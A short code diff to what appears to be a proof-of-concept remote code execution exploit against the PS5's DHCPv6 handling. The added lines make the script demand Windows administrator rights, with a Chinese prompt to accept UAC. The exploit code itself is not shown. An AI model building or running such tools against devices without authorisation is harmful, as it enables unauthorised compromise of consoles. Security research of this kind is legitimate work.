@@ -257,6 +257,17 @@ def craft_exploit(N, txid, cid, iaid, message, fw):
 # ─── 主程序 ─────────────────────────────────────────────────────────
 
 def main():
+    if not any(a in ('-h', '--help') for a in sys.argv[1:]):
+        try:
+            import netenv
+            _st = netenv.ensure_admin()
+        except Exception:
+            _st = True
+        if _st is None:
+            return 0
+        if _st is False:
+            print('  ! 需要管理员权限（UAC 已取消），请重新运行并在弹窗中点击「是」。')
+            return 1
     parser = argparse.ArgumentParser(
         description='PS5 DHCPv6 预认证 RCE 概念验证')
     add_common_args(parser)
